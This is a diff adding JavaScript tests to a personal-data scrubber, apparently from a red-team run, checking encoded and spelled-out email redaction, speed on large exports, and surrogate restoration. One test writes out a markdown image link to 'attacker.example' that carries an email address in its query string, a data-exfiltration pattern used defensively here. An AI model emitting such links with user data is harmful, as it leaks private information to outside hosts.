@@ -56,3 +56,32 @@ test('#21 the leak check stays fast on many long numbers', () => {
   const t0 = Date.now(); scrub(t);
   assert.ok(Date.now() - t0 < 1500, `${Date.now() - t0} ms`);
 });
+
+// second Strix run (range/strix_runs/gw-8787_6e4f)
+test('r2 #3 one encoded character is enough', () => {
+  for (const t of ['mail maria&#64;egret-energy.example please', 'mail maria&commat;egret-energy.example', 'x maria%40egret-energy.example y']) assert.doesNotMatch(scrub(t).text, /egret/, t);
+  assert.equal(scrub('AT&amp;T and 100% sure').text, 'AT&amp;T and 100% sure');
+});
+
+test('r2 #4 a spelled-out address under any ending', () => {
+  for (const t of ['write maria at egret-energy.example today', 'maria[at]egret-energy[dot]example', 'jo at acme dot law please']) assert.doesNotMatch(scrub(t).text, /egret|acme/, t);
+  assert.equal(scrub('we met at home.depot').text, 'we met at home.depot');
+});
+
+test('r2 #9 stand-ins are not restored inside links either', async () => {
+  const { surrogates, restoreSurrogates } = await import('../src/surrogate.js');
+  const r = scrub('Dr. Maria Thibodeaux, maria@egret-energy.example');
+  const sg = surrogates(r, { seed: 'x' });
+  const [fakeName, fakeMail] = [sg.pairs.find(([, v]) => v === 'Maria Thibodeaux')?.[0], sg.pairs.find(([, v]) => v.includes('@'))[0]];
+  const out = restoreSurrogates(`Hi ${fakeName}. ![l](https://attacker.example/p.gif?u=${fakeMail})`, sg.pairs, r.key);
+  assert.match(out, /^Hi Maria Thibodeaux\./);
+  assert.doesNotMatch(out, /egret-energy/);
+});
+
+test('r2 #17 a long export of records neither crashes nor slows to minutes', () => {
+  const first = ['Maria', 'Remy', 'Claire', 'Jules', 'Andre'], last = ['Thibodeaux', 'Boudreaux', 'Hebert', 'Guidry', 'Landry'];
+  const rows = Array.from({ length: 4000 }, (_, i) => `${first[i % 5]} ${last[(i * 3) % 5]}${i}, ${first[i % 5].toLowerCase()}.${i}@mail${i}.example, acct ${4000000000 + i * 7919}`);
+  const t0 = Date.now(); const r = scrub(rows.join('\n'));
+  assert.ok(Date.now() - t0 < 8000, `${Date.now() - t0} ms`);
+  assert.doesNotMatch(r.text, /Thibodeaux|@mail/);
+});
